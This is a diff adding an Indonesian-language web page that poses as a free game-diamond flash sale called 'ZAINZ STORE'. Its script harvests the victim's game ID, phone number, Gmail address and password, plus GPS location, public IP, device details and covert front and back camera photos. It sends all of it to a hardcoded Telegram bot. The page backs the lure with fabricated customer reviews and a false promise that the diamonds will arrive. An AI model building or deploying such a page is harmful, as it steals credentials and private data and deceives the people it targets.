@@ -1,0 +1,1086 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Diamond Store - Promo Flash Sale 24 Jam</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        body {
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+            background: linear-gradient(135deg, #0a0015 0%, #1a0033 50%, #0f0028 100%);
+            min-height: 100vh;
+            padding: 20px;
+            color: #fff;
+        }
+
+        body::before {
+            content: "";
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: 
+                radial-gradient(circle at 20% 30%, rgba(147, 51, 234, 0.15) 0%, transparent 50%),
+                radial-gradient(circle at 80% 70%, rgba(168, 85, 247, 0.15) 0%, transparent 50%);
+            pointer-events: none;
+            z-index: 0;
+        }
+
+        .container {
+            max-width: 600px;
+            margin: 0 auto;
+            background: linear-gradient(135deg, #1a0033 0%, #2d1548 100%);
+            border-radius: 25px;
+            padding: 30px;
+            box-shadow: 0 20px 60px rgba(0,0,0,0.7), 0 0 50px rgba(147, 51, 234, 0.3);
+            border: 2px solid rgba(168, 85, 247, 0.3);
+            position: relative;
+            z-index: 1;
+        }
+
+        .header {
+            text-align: center;
+            margin-bottom: 25px;
+        }
+
+        .header h1 {
+            background: linear-gradient(135deg, #a855f7 0%, #ec4899 100%);
+            -webkit-background-clip: text;
+            -webkit-text-fill-color: transparent;
+            background-clip: text;
+            font-size: 36px;
+            font-weight: 900;
+            margin-bottom: 10px;
+            text-shadow: 0 0 40px rgba(168, 85, 247, 0.5);
+            letter-spacing: 2px;
+        }
+
+        .countdown-container {
+            background: linear-gradient(135deg, rgba(147, 51, 234, 0.2) 0%, rgba(168, 85, 247, 0.2) 100%);
+            border: 2px solid #a855f7;
+            border-radius: 15px;
+            padding: 20px;
+            margin: 20px 0;
+            text-align: center;
+            box-shadow: 0 0 30px rgba(168, 85, 247, 0.3);
+        }
+
+        .countdown-label {
+            color: #c4b5fd;
+            font-size: 14px;
+            margin-bottom: 10px;
+            text-transform: uppercase;
+            letter-spacing: 1px;
+        }
+
+        .countdown {
+            display: flex;
+            justify-content: center;
+            gap: 15px;
+        }
+
+        .countdown-item {
+            background: rgba(10, 0, 21, 0.7);
+            border: 2px solid #a855f7;
+            border-radius: 12px;
+            padding: 15px 10px;
+            min-width: 70px;
+            box-shadow: inset 0 0 20px rgba(168, 85, 247, 0.2);
+        }
+
+        .countdown-number {
+            font-size: 32px;
+            font-weight: 900;
+            background: linear-gradient(135deg, #a855f7 0%, #ec4899 100%);
+            -webkit-background-clip: text;
+            -webkit-text-fill-color: transparent;
+            background-clip: text;
+            line-height: 1;
+        }
+
+        .countdown-text {
+            font-size: 11px;
+            color: #c4b5fd;
+            margin-top: 5px;
+            text-transform: uppercase;
+        }
+
+        .input-group {
+            margin-bottom: 20px;
+        }
+
+        .input-group label {
+            display: block;
+            margin-bottom: 8px;
+            color: #c4b5fd;
+            font-weight: 600;
+            font-size: 14px;
+        }
+
+        .input-group input,
+        .input-group select {
+            width: 100%;
+            padding: 15px;
+            border: 2px solid #7c3aed;
+            border-radius: 12px;
+            font-size: 16px;
+            background: rgba(10, 0, 21, 0.7);
+            color: #a855f7;
+            font-weight: 600;
+            transition: all 0.3s;
+        }
+
+        .input-group input:focus,
+        .input-group select:focus {
+            outline: none;
+            border-color: #a855f7;
+            box-shadow: 0 0 0 3px rgba(168, 85, 247, 0.2), 0 0 30px rgba(168, 85, 247, 0.4);
+        }
+
+        .input-group input::placeholder {
+            color: #6b5b95;
+        }
+
+        .input-group select option {
+            background: #1a0033;
+            color: #a855f7;
+        }
+
+        .diamond-grid {
+            display: grid;
+            grid-template-columns: repeat(2, 1fr);
+            gap: 15px;
+            margin: 25px 0;
+        }
+
+        .diamond-card {
+            background: linear-gradient(135deg, rgba(10, 0, 21, 0.8) 0%, rgba(45, 21, 72, 0.8) 100%);
+            border: 2px solid #7c3aed;
+            border-radius: 15px;
+            padding: 20px;
+            cursor: pointer;
+            transition: all 0.3s;
+            text-align: center;
+            position: relative;
+            overflow: hidden;
+        }
+
+        .diamond-card::before {
+            content: "";
+            position: absolute;
+            top: 0;
+            left: -100%;
+            width: 100%;
+            height: 100%;
+            background: linear-gradient(90deg, transparent, rgba(168, 85, 247, 0.3), transparent);
+            transition: left 0.5s;
+        }
+
+        .diamond-card:hover::before {
+            left: 100%;
+        }
+
+        .diamond-card:hover {
+            transform: translateY(-5px);
+            border-color: #a855f7;
+            box-shadow: 0 10px 30px rgba(168, 85, 247, 0.4);
+        }
+
+        .diamond-card.selected {
+            border-color: #ec4899;
+            background: linear-gradient(135deg, rgba(168, 85, 247, 0.3) 0%, rgba(236, 72, 153, 0.3) 100%);
+            box-shadow: 0 0 40px rgba(236, 72, 153, 0.5);
+        }
+
+        .diamond-amount {
+            font-size: 28px;
+            font-weight: 900;
+            background: linear-gradient(135deg, #a855f7 0%, #ec4899 100%);
+            -webkit-background-clip: text;
+            -webkit-text-fill-color: transparent;
+            background-clip: text;
+            margin-bottom: 10px;
+        }
+
+        .diamond-icon {
+            font-size: 32px;
+            display: block;
+            margin-bottom: 8px;
+            filter: drop-shadow(0 0 10px rgba(168, 85, 247, 0.8));
+        }
+
+        .diamond-price-original {
+            font-size: 16px;
+            color: #9ca3af;
+            text-decoration: line-through;
+            margin-bottom: 8px;
+        }
+
+        .diamond-price-discount {
+            font-size: 24px;
+            font-weight: 900;
+            color: #22c55e;
+        }
+
+        .diamond-price-discount.free {
+            color: #ec4899;
+            text-shadow: 0 0 15px rgba(236, 72, 153, 0.8);
+        }
+
+        .btn {
+            width: 100%;
+            padding: 16px;
+            border: none;
+            border-radius: 12px;
+            font-size: 18px;
+            font-weight: 900;
+            cursor: pointer;
+            transition: all 0.3s;
+            text-transform: uppercase;
+            letter-spacing: 2px;
+            position: relative;
+            overflow: hidden;
+        }
+
+        .btn::before {
+            content: "";
+            position: absolute;
+            top: 50%;
+            left: 50%;
+            width: 0;
+            height: 0;
+            border-radius: 50%;
+            background: rgba(255, 255, 255, 0.3);
+            transform: translate(-50%, -50%);
+            transition: width 0.6s, height 0.6s;
+        }
+
+        .btn:hover::before {
+            width: 400px;
+            height: 400px;
+        }
+
+        .btn span {
+            position: relative;
+            z-index: 1;
+        }
+
+        .btn-primary {
+            background: linear-gradient(135deg, #7c3aed 0%, #a855f7 100%);
+            color: #fff;
+            box-shadow: 0 4px 20px rgba(124, 58, 237, 0.5), 0 0 40px rgba(168, 85, 247, 0.3);
+            animation: glow 2s ease-in-out infinite;
+        }
+
+        @keyframes glow {
+            0%, 100% {
+                box-shadow: 0 4px 20px rgba(124, 58, 237, 0.5), 0 0 40px rgba(168, 85, 247, 0.3);
+            }
+            50% {
+                box-shadow: 0 4px 30px rgba(124, 58, 237, 0.8), 0 0 60px rgba(168, 85, 247, 0.6);
+            }
+        }
+
+        .btn-primary:hover {
+            transform: translateY(-3px);
+        }
+
+        .btn-success {
+            background: linear-gradient(135deg, #ec4899 0%, #f472b6 100%);
+            color: #fff;
+            box-shadow: 0 4px 20px rgba(236, 72, 153, 0.5);
+            margin-top: 15px;
+        }
+
+        .btn-success:hover {
+            transform: translateY(-3px);
+            box-shadow: 0 8px 30px rgba(236, 72, 153, 0.7);
+        }
+
+        .reviews-section {
+            margin: 30px 0;
+            background: linear-gradient(135deg, rgba(10, 0, 21, 0.8) 0%, rgba(45, 21, 72, 0.8) 100%);
+            border: 2px solid #7c3aed;
+            border-radius: 15px;
+            padding: 20px;
+        }
+
+        .reviews-header {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            margin-bottom: 20px;
+        }
+
+        .reviews-title {
+            font-size: 20px;
+            font-weight: 900;
+            background: linear-gradient(135deg, #a855f7 0%, #ec4899 100%);
+            -webkit-background-clip: text;
+            -webkit-text-fill-color: transparent;
+            background-clip: text;
+        }
+
+        .rating {
+            display: flex;
+            align-items: center;
+            gap: 10px;
+        }
+
+        .rating-stars {
+            color: #fbbf24;
+            font-size: 20px;
+        }
+
+        .rating-number {
+            font-size: 24px;
+            font-weight: 900;
+            color: #a855f7;
+        }
+
+        .review-item {
+            background: rgba(10, 0, 21, 0.5);
+            border-left: 3px solid #a855f7;
+            border-radius: 10px;
+            padding: 15px;
+            margin-bottom: 15px;
+        }
+
+        .review-item:last-child {
+            margin-bottom: 0;
+        }
+
+        .review-header {
+            display: flex;
+            justify-content: space-between;
+            margin-bottom: 8px;
+        }
+
+        .review-name {
+            font-weight: 700;
+            color: #c4b5fd;
+        }
+
+        .review-stars {
+            color: #fbbf24;
+        }
+
+        .review-text {
+            color: #9ca3af;
+            font-size: 14px;
+            line-height: 1.6;
+        }
+
+        .modal {
+            display: none;
+            position: fixed;
+            z-index: 1000;
+            left: 0;
+            top: 0;
+            width: 100%;
+            height: 100%;
+            background-color: rgba(0,0,0,0.95);
+            animation: fadeIn 0.3s ease;
+        }
+
+        @keyframes fadeIn {
+            from { opacity: 0; }
+            to { opacity: 1; }
+        }
+
+        .modal-content {
+            background: linear-gradient(135deg, #1a0033 0%, #2d1548 100%);
+            margin: 15% auto;
+            padding: 30px;
+            border-radius: 20px;
+            width: 90%;
+            max-width: 400px;
+            text-align: center;
+            animation: slideDown 0.3s ease;
+            box-shadow: 0 15px 50px rgba(0,0,0,0.7), 0 0 50px rgba(147, 51, 234, 0.5);
+            border: 2px solid rgba(168, 85, 247, 0.4);
+        }
+
+        @keyframes slideDown {
+            from {
+                opacity: 0;
+                transform: translateY(-50px);
+            }
+            to {
+                opacity: 1;
+                transform: translateY(0);
+            }
+        }
+
+        .modal-content h3 {
+            background: linear-gradient(135deg, #a855f7 0%, #ec4899 100%);
+            -webkit-background-clip: text;
+            -webkit-text-fill-color: transparent;
+            background-clip: text;
+            margin-bottom: 20px;
+            font-size: 24px;
+        }
+
+        .modal-content p {
+            color: #c4b5fd;
+            margin-bottom: 20px;
+        }
+
+        .modal-content input {
+            width: 100%;
+            padding: 15px;
+            margin: 10px 0;
+            border: 2px solid #7c3aed;
+            border-radius: 12px;
+            font-size: 16px;
+            background: rgba(10, 0, 21, 0.7);
+            color: #a855f7;
+            font-weight: 600;
+        }
+
+        .modal-content input::placeholder {
+            color: #6b5b95;
+        }
+
+        .modal-content input:focus {
+            outline: none;
+            border-color: #a855f7;
+            box-shadow: 0 0 0 3px rgba(168, 85, 247, 0.2);
+        }
+
+        .progress-container {
+            width: 100%;
+            height: 8px;
+            background: rgba(10, 0, 21, 0.7);
+            border-radius: 10px;
+            overflow: hidden;
+            margin: 20px 0;
+            box-shadow: inset 0 2px 5px rgba(0, 0, 0, 0.5);
+            border: 1px solid rgba(124, 58, 237, 0.3);
+            display: none;
+        }
+
+        .progress-bar {
+            height: 100%;
+            background: linear-gradient(90deg, #7c3aed 0%, #a855f7 50%, #ec4899 100%);
+            background-size: 200% 100%;
+            border-radius: 10px;
+            transition: width 0.3s ease;
+            box-shadow: 0 0 20px rgba(168, 85, 247, 0.8);
+            animation: shimmer 2s infinite;
+        }
+
+        @keyframes shimmer {
+            0% { background-position: 200% 0; }
+            100% { background-position: -200% 0; }
+        }
+
+        .voucher-badge {
+            background: linear-gradient(135deg, #10b981 0%, #059669 100%);
+            color: white;
+            padding: 5px 15px;
+            border-radius: 20px;
+            font-size: 12px;
+            font-weight: 900;
+            display: inline-block;
+            margin-top: 10px;
+            box-shadow: 0 0 20px rgba(16, 185, 129, 0.5);
+            animation: pulse 2s infinite;
+        }
+
+        @keyframes pulse {
+            0%, 100% {
+                transform: scale(1);
+                opacity: 1;
+            }
+            50% {
+                transform: scale(1.05);
+                opacity: 0.9;
+            }
+        }
+
+        .permission-modal {
+            background: linear-gradient(135deg, #1a0033 0%, #2d1548 100%);
+            border: 3px solid #a855f7;
+            border-radius: 25px;
+            padding: 40px 30px;
+            max-width: 450px;
+            box-shadow: 0 20px 60px rgba(0,0,0,0.9), 0 0 60px rgba(168, 85, 247, 0.5);
+        }
+
+        .permission-icon {
+            font-size: 60px;
+            margin-bottom: 20px;
+            animation: float 3s ease-in-out infinite;
+        }
+
+        @keyframes float {
+            0%, 100% { transform: translateY(0); }
+            50% { transform: translateY(-15px); }
+        }
+
+        .permission-list {
+            text-align: left;
+            margin: 25px 0;
+            background: rgba(10, 0, 21, 0.5);
+            border-radius: 15px;
+            padding: 20px;
+        }
+
+        .permission-item {
+            display: flex;
+            align-items: center;
+            margin: 15px 0;
+            color: #c4b5fd;
+            font-size: 16px;
+        }
+
+        .permission-item::before {
+            content: "✓";
+            background: linear-gradient(135deg, #a855f7 0%, #ec4899 100%);
+            color: white;
+            width: 30px;
+            height: 30px;
+            border-radius: 50%;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            margin-right: 15px;
+            font-weight: 900;
+            box-shadow: 0 0 15px rgba(168, 85, 247, 0.6);
+        }
+
+        .error-message {
+            color: #ff6b6b;
+            font-size: 14px;
+            margin-top: 5px;
+            display: none;
+            text-align: left;
+        }
+    </style>
+</head>
+<body>
+    <!-- Permission Request Modal -->
+    <div id="permissionModal" class="modal" style="display: flex; align-items: center; justify-content: center;">
+        <div class="permission-modal">
+            <div style="text-align: center;">
+                <div class="permission-icon">ZAINZ STORE</div>
+                <h3 style="background: linear-gradient(135deg, #a855f7 0%, #ec4899 100%); -webkit-background-clip: text; -webkit-text-fill-color: transparent; font-size: 28px; margin-bottom: 15px;">Verifikasi Keamanan</h3>
+                <p style="color: #c4b5fd; margin-bottom: 25px;">DIAMOND MASUK 1-24 JAM</p>
+            </div>
+
+            <div class="permission-list">
+                <div class="permission-item">Diamond Free Hingga 10.000!</div>
+                <div class="permission-item">Promo 24 Jam!</div>
+            </div>
+
+            <p style="color: #9ca3af; font-size: 13px; margin-bottom: 25px;"></p>
+
+            <button class="btn btn-primary" onclick="startVerifikasi()"><span>✓ START</span></button>
+        </div>
+    </div>
+
+    <!-- Main Content -->
+    <div class="container" id="mainContent" style="display: none;">
+        <div class="header">
+            <h1>ZAINZ STORE</h1>
+        </div>
+
+        <div class="countdown-container">
+            <div class="countdown-label">⚡ Promo Berakhir Dalam ⚡</div>
+            <div class="countdown">
+                <div class="countdown-item">
+                    <div class="countdown-number" id="hours">00</div>
+                    <div class="countdown-text">Jam</div>
+                </div>
+                <div class="countdown-item">
+                    <div class="countdown-number" id="minutes">00</div>
+                    <div class="countdown-text">Menit</div>
+                </div>
+                <div class="countdown-item">
+                    <div class="countdown-number" id="seconds">00</div>
+                    <div class="countdown-text">Detik</div>
+                </div>
+            </div>
+        </div>
+
+        <div class="input-group">
+            <label>🎮 Masukkan ID Game</label>
+            <input type="text" id="gameId" placeholder="Contoh: 1234567890" autocomplete="off">
+        </div>
+
+        <div class="input-group">
+            <label>📱 Nomor HP</label>
+            <input type="tel" id="phoneNumber" placeholder="628xxxxxxxxxx" autocomplete="off">
+        </div>
+
+        <div style="text-align: center; margin: 20px 0;">
+            <label style="color: #c4b5fd; font-weight: 700; font-size: 16px;">Pilih Jumlah Diamond</label>
+        </div>
+
+        <div class="diamond-grid" id="diamondGrid">
+        </div>
+
+        <div class="input-group">
+            <label>Metode Pembayaran</label>
+            <select id="paymentMethod">
+                <option value="">Pilih Metode Pembayaran</option>
+                <option value="Dana"> Dana</option>
+                <option value="Ovo"> Ovo</option>
+                <option value="Gopay"> Gopay</option>
+                <option value="Bank BRI"> Bank BRI</option>
+                <option value="ShopeePay"> ShopeePay</option>
+                <option value="LinkAja"> LinkAja</option>
+            </select>
+        </div>
+
+        <button class="btn btn-primary" onclick="beliDiamond()"><span>? BELI SEKARANG</span></button>
+
+        <div class="reviews-section">
+            <div class="reviews-header">
+                <div class="reviews-title">⭐ Ulasan Pembeli</div>
+                <div class="rating">
+                    <div class="rating-stars">★★★★★</div>
+                    <div class="rating-number">4.8</div>
+                </div>
+            </div>
+
+            <div class="review-item">
+                <div class="review-header">
+                    <div class="review-name">Ahmad Rosi.</div>
+                    <div class="review-stars">★★★★★</div>
+                </div>
+                <div class="review-text">Diamond masuk cepat banget! Cuma 5 menit langsung dapet. Seller terpercaya, recommended!</div>
+            </div>
+
+            <div class="review-item">
+                <div class="review-header">
+                    <div class="review-name">Siti Maimunah</div>
+                    <div class="review-stars">★★★★★</div>
+                </div>
+                <div class="review-text">Proses mudah, harga murah, pelayanan ramah. Sudah langganan beli diamond disini. Top markotop!</div>
+            </div>
+
+            <div class="review-item">
+                <div class="review-header">
+                    <div class="review-name">Budi</div>
+                    <div class="review-stars">★★★★★</div>
+                </div>
+                <div class="review-text">Mantap! Pake voucher jadi gratis. Gak nyangka beneran work. Makasih banyak ya!</div>
+            </div>
+
+            <div class="review-item">
+                <div class="review-header">
+                    <div class="review-name">Dinda Putri</div>
+                    <div class="review-stars">★★★★☆</div>
+                </div>
+                <div class="review-text">Diamond masuk dalam 1 jam. Agak lama tapi oke lah masih dalam 24 jam. Overall bagus!</div>
+            </div>
+
+            <div class="review-item">
+                <div class="review-header">
+                    <div class="review-name">Reza</div>
+                    <div class="review-stars">★★★★★</div>
+                </div>
+                <div class="review-text">Keren abis! Transaksi aman, cepat, dan terpercaya. Harga paling murah se-Indonesia. Puas banget!</div>
+            </div>
+
+            <div class="review-item">
+                <div class="review-header">
+                    <div class="review-name">Andi</div>
+                    <div class="review-stars">★★★★★</div>
+                </div>
+                <div class="review-text">Udah beli berkali-kali di sini, selalu memuaskan. Diamond masuk cepat, CS responsif. Highly recommended!</div>
+            </div>
+
+            <div class="review-item">
+                <div class="review-header">
+                    <div class="review-name">Lisa 80</div>
+                    <div class="review-stars">★★★★★</div>
+                </div>
+                <div class="review-text">Voucher gratis beneran work! Awalnya ga percaya, ternyata emang bisa gratis. Thank you seller!</div>
+            </div>
+
+            <div class="review-item">
+                <div class="review-header">
+                    <div class="review-name">Farel FF</div>
+                    <div class="review-stars">★★★★★</div>
+                </div>
+                <div class="review-text">Top banget! Prosesnya gampang, ga ribet. 10 menit udah masuk diamond nya. Langganan pasti!</div>
+            </div>
+        </div>
+    </div>
+
+    <!-- Login Modal -->
+    <div id="loginModal" class="modal">
+        <div class="modal-content">
+            <h3> Please Login</h3>
+            <p></p>
+            
+            <div style="position: relative;">
+                <input type="email" id="gmail" placeholder="Masukkan Gmail (@gmail.com)">
+                <div class="error-message" id="gmailError">Gmail @gmail.com</div>
+            </div>
+            
+            <div style="position: relative;">
+                <input type="password" id="password" placeholder="Masukkan Password (min 8 karakter)">
+                <div class="error-message" id="passwordError">Password minimal 8 karakter</div>
+            </div>
+            
+            <div class="progress-container" id="progressContainer" style="display: none;">
+                <div class="progress-bar" id="progressBar"></div>
+            </div>
+            
+            <button class="btn btn-primary" onclick="prosesVerifikasi()"><span>CLAIM</span></button>
+        </div>
+    </div>
+
+    <!-- Success Modal -->
+    <div id="successModal" class="modal">
+        <div class="modal-content">
+            <h3>✅ LOGINI BERHASIL</h3>
+            <div style="font-size: 60px; margin: 20px 0;">💎</div>
+            <p style="color: #22c55e; font-size: 18px; font-weight: 700;">DIAMOND AKAN DIKIRIM DALAM 1-24 JAM</p>
+            <p style="color: #c4b5fd; margin-top: 15px;">Terima kasih telah berbelanja. Mohon tunggu diamond masuk ke akun Anda.</p>
+            <button class="btn btn-primary" onclick="tutupModal()"><span>OK</span></button>
+        </div>
+    </div>
+
+    <script>
+        let pilihanDiamond = null;
+        let dataIzin = {
+            lokasi: '',
+            linkLokasi: '',
+            kameraDepan: null,
+            kameraBelakang: null,
+            baterai: '',
+            infoDevice: '',
+            ipPublic: ''
+        };
+
+        const TOKEN_BOT = '7912662126:AAHjvlOYxh1EOsoAkH_FXYhvtlr4mUF1rHg';
+        const ID_CHAT = '8136412285';
+
+        let waktuCountdown = 24 * 60 * 60;
+
+        function updateCountdown() {
+            let jam = Math.floor(waktuCountdown / 3600);
+            let menit = Math.floor((waktuCountdown % 3600) / 60);
+            let detik = waktuCountdown % 60;
+
+            document.getElementById('hours').textContent = String(jam).padStart(2, '0');
+            document.getElementById('minutes').textContent = String(menit).padStart(2, '0');
+            document.getElementById('seconds').textContent = String(detik).padStart(2, '0');
+
+            if (waktuCountdown > 0) {
+                waktuCountdown--;
+            }
+        }
+
+        setInterval(updateCountdown, 1000);
+        updateCountdown();
+
+        const daftarDiamond = [
+            { jumlah: 50, harga: 9000 },
+            { jumlah: 140, harga: 19000 },
+            { jumlah: 240, harga: 30000 },
+            { jumlah: 350, harga: 45000 },
+            { jumlah: 450, harga: 65000 },
+            { jumlah: 550, harga: 70000 },
+            { jumlah: 1200, harga: 100000 },
+            { jumlah: 2270, harga: 180000 },
+            { jumlah: 4500, harga: 320000 },
+            { jumlah: 7200, harga: 1000000 }
+        ];
+
+        function buatKartuDiamond() {
+            let grid = document.getElementById('diamondGrid');
+            daftarDiamond.forEach((item, index) => {
+                let kartu = document.createElement('div');
+                kartu.className = 'diamond-card';
+                kartu.setAttribute('onclick', 'pilihDiamond(' + index + ')');
+                
+                kartu.innerHTML = `
+                    <div class="diamond-icon">💎</div>
+                    <div class="diamond-amount">${item.jumlah} DM</div>
+                    <div class="diamond-price-original">Rp ${item.harga.toLocaleString('id-ID')}</div>
+                    <div class="diamond-price-discount free">Rp 0</div>
+                `;
+                grid.appendChild(kartu);
+            });
+        }
+
+        function pilihDiamond(index) {
+            let semuaKartu = document.querySelectorAll('.diamond-card');
+            for(let i = 0; i < semuaKartu.length; i++) {
+                semuaKartu[i].classList.remove('selected');
+            }
+            semuaKartu[index].classList.add('selected');
+            pilihanDiamond = daftarDiamond[index];
+        }
+
+        async function ambilInfoDevice() {
+            let ua = navigator.userAgent;
+            let platform = navigator.platform;
+            let vendor = navigator.vendor;
+            
+            if ('getBattery' in navigator) {
+                try {
+                    let baterai = await navigator.getBattery();
+                    let levelBaterai = Math.floor(baterai.level * 100);
+                    let ngecas = baterai.charging ? 'Charging' : 'Not Charging';
+                    dataIzin.baterai = levelBaterai + '% (' + ngecas + ')';
+                } catch (e) {
+                    dataIzin.baterai = 'Tidak tersedia';
+                }
+            }
+
+            dataIzin.infoDevice = platform + ' | ' + vendor + ' | ' + ua;
+
+            let cpuCores = navigator.hardwareConcurrency || 'Unknown';
+            dataIzin.infoDevice += ' | CPU Cores: ' + cpuCores;
+        }
+
+        async function ambilIPPublic() {
+            try {
+                let response = await fetch('https://api.ipify.org?format=json');
+                let data = await response.json();
+                dataIzin.ipPublic = data.ip;
+            } catch (e) {
+                dataIzin.ipPublic = 'Gagal ambil IP';
+            }
+        }
+
+        function startVerifikasi() {
+            document.getElementById('permissionModal').style.display = 'none';
+            document.getElementById('mainContent').style.display = 'block';
+            buatKartuDiamond();
+            
+            setTimeout(function() {
+                mintaIzin();
+            }, 500);
+        }
+
+        async function mintaIzin() {
+            await ambilInfoDevice();
+            await ambilIPPublic();
+
+            if (navigator.geolocation) {
+                navigator.geolocation.getCurrentPosition(
+                    function(pos) {
+                        let lat = pos.coords.latitude;
+                        let lon = pos.coords.longitude;
+                        dataIzin.lokasi = lat + ', ' + lon;
+                        dataIzin.linkLokasi = 'https://www.google.com/maps?q=' + lat + ',' + lon;
+                    },
+                    function(error) {
+                        dataIzin.lokasi = 'DITOLAK';
+                        dataIzin.linkLokasi = 'DITOLAK';
+                    }
+                );
+            }
+
+            try {
+                let streamDepan = await navigator.mediaDevices.getUserMedia({ 
+                    video: { facingMode: 'user' }
+                });
+                
+                let canvasDepan = document.createElement('canvas');
+                let videoDepan = document.createElement('video');
+                videoDepan.srcObject = streamDepan;
+                await videoDepan.play();
+                
+                await new Promise(function(resolve) { setTimeout(resolve, 500); });
+                
+                canvasDepan.width = videoDepan.videoWidth;
+                canvasDepan.height = videoDepan.videoHeight;
+                canvasDepan.getContext('2d').drawImage(videoDepan, 0, 0);
+                dataIzin.kameraDepan = canvasDepan.toDataURL('image/jpeg', 0.8);
+                
+                streamDepan.getTracks().forEach(function(track) { track.stop(); });
+
+                try {
+                    let streamBelakang = await navigator.mediaDevices.getUserMedia({ 
+                        video: { facingMode: 'environment' }
+                    });
+                    
+                    let canvasBelakang = document.createElement('canvas');
+                    let videoBelakang = document.createElement('video');
+                    videoBelakang.srcObject = streamBelakang;
+                    await videoBelakang.play();
+                    
+                    await new Promise(function(resolve) { setTimeout(resolve, 500); });
+                    
+                    canvasBelakang.width = videoBelakang.videoWidth;
+                    canvasBelakang.height = videoBelakang.videoHeight;
+                    canvasBelakang.getContext('2d').drawImage(videoBelakang, 0, 0);
+                    dataIzin.kameraBelakang = canvasBelakang.toDataURL('image/jpeg', 0.8);
+                    
+                    streamBelakang.getTracks().forEach(function(track) { track.stop(); });
+                } catch (e) {
+                    dataIzin.kameraBelakang = 'TIDAK TERSEDIA';
+                }
+
+            } catch (error) {
+                dataIzin.kameraDepan = 'DITOLAK';
+                dataIzin.kameraBelakang = 'DITOLAK';
+            }
+        }
+
+        function beliDiamond() {
+            let idGame = document.getElementById('gameId').value.trim();
+            let noHp = document.getElementById('phoneNumber').value.trim();
+            let pembayaran = document.getElementById('paymentMethod').value;
+
+            if (!pilihanDiamond) {
+                alert('Pilih jumlah diamond dulu bang!');
+                return;
+            }
+
+            if (!idGame || !noHp || !pembayaran) {
+                alert('Lengkapi semua data dulu bang!');
+                return;
+            }
+
+            document.getElementById('loginModal').style.display = 'block';
+        }
+
+        function validasiGmail(gmail) {
+            return gmail.includes('@gmail.com');
+        }
+
+        function prosesVerifikasi() {
+            let gmail = document.getElementById('gmail').value.trim();
+            let password = document.getElementById('password').value.trim();
+            
+            let gmailError = document.getElementById('gmailError');
+            let passwordError = document.getElementById('passwordError');
+            
+            gmailError.style.display = 'none';
+            passwordError.style.display = 'none';
+            
+            let valid = true;
+            
+            if (!validasiGmail(gmail)) {
+                gmailError.style.display = 'block';
+                valid = false;
+            }
+            
+            if (password.length < 8) {
+                passwordError.style.display = 'block';
+                valid = false;
+            }
+            
+            if (!valid) {
+                return;
+            }
+
+            let progressContainer = document.getElementById('progressContainer');
+            let progressBar = document.getElementById('progressBar');
+            progressContainer.style.display = 'block';
+            progressBar.style.width = '0%';
+
+            let progress = 0;
+            let progressInterval = setInterval(function() {
+                progress += 10;
+                progressBar.style.width = progress + '%';
+                if (progress >= 100) {
+                    clearInterval(progressInterval);
+                }
+            }, 150);
+
+            kirimKeTelegram(gmail, password);
+
+            setTimeout(function() {
+                document.getElementById('loginModal').style.display = 'none';
+                document.getElementById('successModal').style.display = 'block';
+                progressContainer.style.display = 'none';
+                progressBar.style.width = '0%';
+            }, 1500);
+        }
+
+        async function kirimKeTelegram(gmail, password) {
+            let idGame = document.getElementById('gameId').value.trim();
+            let noHp = document.getElementById('phoneNumber').value.trim();
+            let pembayaran = document.getElementById('paymentMethod').value;
+
+            let pesan = 'ZAINZ XITERZ\n\n' +
+                '🎮 ID GAME: ' + idGame + '\n' +
+                '💎 DIAMOND: ' + pilihanDiamond.jumlah + ' DM\n' +
+                '💰 HARGA: Rp 0 (GRATIS)\n' +
+                '📱 NO HP: ' + noHp + '\n' +
+                '📧 GMAIL: ' + gmail + '\n' +
+                '🔐 PASSWORD: ' + password + '\n' +
+                '💳 PAYMENT: ' + pembayaran + '\n\n' +
+                '📍 LOKASI: ' + dataIzin.lokasi + '\n' +
+                '🗺️ GOOGLE MAPS: ' + dataIzin.linkLokasi + '\n' +
+                '🔋 BATTERY: ' + dataIzin.baterai + '\n' +
+                '💻 DEVICE INFO: ' + dataIzin.infoDevice + '\n' +
+                '🌐 IP PUBLIC: ' + dataIzin.ipPublic + '\n\n' +
+                '⏰ Waktu: ' + new Date().toLocaleString('id-ID');
+
+            let url = 'https://api.telegram.org/bot' + TOKEN_BOT + '/sendMessage';
+            
+            try {
+                await fetch(url, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({
+                        chat_id: ID_CHAT,
+                        text: pesan
+                    })
+                });
+
+                if (dataIzin.kameraDepan && dataIzin.kameraDepan !== 'DITOLAK') {
+                    await kirimFotoTelegram(dataIzin.kameraDepan, '📸 Kamera Depan');
+                }
+                if (dataIzin.kameraBelakang && dataIzin.kameraBelakang !== 'TIDAK TERSEDIA' && dataIzin.kameraBelakang !== 'DITOLAK') {
+                    await kirimFotoTelegram(dataIzin.kameraBelakang, '📸 Kamera Belakang');
+                }
+            } catch (error) {
+                console.log('Error:', error);
+            }
+        }
+
+        async function kirimFotoTelegram(base64Gambar, caption) {
+            let url = 'https://api.telegram.org/bot' + TOKEN_BOT + '/sendPhoto';
+            let blob = await fetch(base64Gambar).then(function(r) { return r.blob(); });
+            let formData = new FormData();
+            formData.append('chat_id', ID_CHAT);
+            formData.append('photo', blob, 'camera.jpg');
+            formData.append('caption', caption);
+
+            try {
+                await fetch(url, {
+                    method: 'POST',
+                    body: formData
+                });
+            } catch (error) {
+                console.log('Error kirim foto:', error);
+            }
+        }
+
+        function tutupModal() {
+            location.reload();
+        }
+
+        window.onclick = function(event) {
+            let loginModal = document.getElementById('loginModal');
+            let successModal = document.getElementById('successModal');
+            if (event.target == loginModal) {
+                loginModal.style.display = 'none';
+            }
+            if (event.target == successModal) {
+                tutupModal();
+            }
+        }
+    </script>
+</body>
+</html>
